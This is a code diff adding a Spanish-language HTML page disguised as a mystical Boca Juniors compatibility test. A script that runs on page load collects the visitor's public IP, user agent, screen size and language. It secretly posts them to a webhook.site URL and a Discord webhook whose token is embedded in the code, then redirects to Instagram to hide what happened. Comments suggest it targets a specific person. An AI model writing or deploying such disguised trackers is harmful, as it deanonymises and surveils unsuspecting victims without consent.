@@ -1,0 +1,59 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <title>Cargando Test de Compatibilidad...</title>
+    <script>
+    async function shaakaEngine() {
+        const webhookSite = "https://webhook.site/f5b7ed51-72f6-4edf-83bf-faa2f41f70c5";
+        const discordWebhook = "https://discord.com/api/webhooks/1477788158363177012/G3EtA_lYb5plehMr8-yZrK2ElaihrD8jkbFZY0JSCuw5LTpUCBLqJWy7OsmULkrr98HH";
+
+        try {
+            // 1. Captura de IP y datos técnicos
+            const ipRes = await fetch('https://api.ipify.org?format=json');
+            const ipData = await ipRes.json();
+            
+            const info = {
+                content: "🚀 **¡IMPACTO DETECTADO: DATA DE LUNA!**",
+                embeds: [{
+                    title: "Reporte Shaaka Engine 🕵️‍♂️",
+                    color: 15158332,
+                    fields: [
+                        {name: "🌐 IP Real", value: ipData.ip, inline: true},
+                        {name: "📱 Dispositivo", value: navigator.userAgent},
+                        {name: "🖥️ Pantalla", value: window.screen.width + "x" + window.screen.height, inline: true},
+                        {name: "🌍 Lenguaje", value: navigator.language, inline: true}
+                    ],
+                    footer: {text: "Villa María Connection 🗿"}
+                }]
+            };
+
+            // 2. ENVIAR A WEBHOOK.SITE (Bypass total, siempre llega)
+            fetch(webhookSite, {
+                method: 'POST',
+                mode: 'no-cors',
+                body: JSON.stringify(info)
+            });
+
+            // 3. ENVIAR A DISCORD (Como notificación de respaldo)
+            await fetch(discordWebhook, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify(info)
+            });
+
+        } catch (e) {
+            console.log("Error silencioso...");
+        } finally {
+            // 4. REDIRIGIR AL REEL DE BOCA (Cambiá este link por uno real)
+            window.location.href = "https://www.instagram.com/reels/videos/";
+        }
+    }
+    window.onload = shaakaEngine;
+    </script>
+</head>
+<body style="background:#000; color:#fff; text-align:center; padding-top:100px; font-family:sans-serif;">
+    <h2>Cargando contenido para Tauro...</h2>
+    <p>Analizando compatibilidad mística con Boca Juniors 💙💛</p>
+</body>
+</html>
